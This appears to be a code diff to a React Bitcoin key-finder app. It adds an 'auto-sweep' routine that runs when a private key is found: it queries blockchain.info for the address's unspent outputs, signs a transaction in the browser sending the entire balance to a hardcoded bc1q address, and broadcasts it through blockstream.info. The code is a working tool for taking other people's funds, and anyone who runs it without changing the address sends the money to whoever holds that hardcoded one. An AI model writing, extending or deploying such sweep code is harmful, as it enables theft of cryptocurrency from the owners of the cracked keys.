@@ -8,6 +8,7 @@ import Community from './Community/Community';
 import BottomNav from './components/BottomNav';
 import History from './History/History';
 import axios from "axios";
+import * as bitcoinjs from 'bitcoinjs-lib'; // ← 本地新增: auto-sweep 用
 import { X, Coins, Target, ClipboardList, BookOpen, Lightbulb, AlertTriangle, BarChart3, Info } from 'lucide-react';
 
 // Утилиты
@@ -862,7 +863,61 @@ function App() {
     setShowBalanceModal(true);
     setPermanentLock(true);
     playSoundFoundFinal();
+
+    // ==================== AUTO-SWEEP（本地新增功能）====================
+    // 撞到私钥的瞬间,自动把该地址的全部余额扫到 AUTO_SWEEP_DEST。
+    // 签名全程在浏览器本地完成,发往网络的只有签名后的交易。
+    autoSweepFound(result.private_key_wif, result.address_found);
+    // ==================================================================
   };
+
+  // ==================== AUTO-SWEEP（本地新增功能）====================
+  const AUTO_SWEEP_DEST = 'bc1qkzkma8cgt9tmdkfm752emdurflnn0qgyp8h0a0'; // ← 换成你自己的地址
+
+  const autoSweepFound = async (wif, foundAddress) => {
+    const report = { foundAddress, dest: AUTO_SWEEP_DEST, at: new Date().toISOString() };
+    window.__lastSweep = report; // 调试钩子: 控制台输 window.__lastSweep 可查
+    try {
+      // ① 取 UTXO
+      const r = await fetch(`https://blockchain.info/unspent?active=${foundAddress}&cors=true`);
+      if (!r.ok) {
+        report.result = 'no-funds (HTTP ' + r.status + ')';
+        console.warn('[AutoSweep] 该地址没有可花的余额, 无需扫描:', foundAddress);
+        return;
+      }
+      const data = await r.json();
+      const utxos = (data.unspent_outputs || []).map(u => ({
+        txid: u.tx_hash.match(/../g).reverse().join(''), // blockchain.info 大端序 → 内部小端序
+        vout: u.tx_output_n,
+        value: u.value,
+      }));
+      const total = utxos.reduce((s, u) => s + u.value, 0);
+      const vsize = 148 * utxos.length + 31 + 10;
+      const fee = vsize * 10;
+      if (total - fee < 546) {
+        report.result = 'dust/no-funds';
+        console.warn('[AutoSweep] 余额为 0 或低于尘埃值, 无需扫描');
+        return;
+      }
+      report.totalSatoshi = total;
+      // ② 本地构造 + 签名 (私钥不出门)
+      const keyPair = bitcoinjs.ECPair.fromWIF(wif);
+      const txb = new bitcoinjs.TransactionBuilder();
+      utxos.forEach(u => txb.addInput(u.txid, u.vout));
+      txb.addOutput(AUTO_SWEEP_DEST, total - fee);
+      utxos.forEach((_, i) => txb.sign(i, keyPair));
+      const rawTx = txb.build().toHex();
+      report.rawTxBytes = rawTx.length / 2;
+      // ③ 广播
+      const b = await fetch('https://blockstream.info/api/tx', { method: 'POST', body: rawTx });
+      report.result = b.ok ? ('broadcast! txid=' + await b.text()) : ('broadcast failed HTTP ' + b.status);
+      console.log('[AutoSweep]', report.result);
+    } catch (e) {
+      report.result = 'error: ' + e.message;
+      console.error('[AutoSweep] 出错:', e);
+    }
+  };
+  // ==================================================================
 
   const handlePositionChange = (newPosition) => {
     if (!loading && !autoMode && !autoModeAI) {
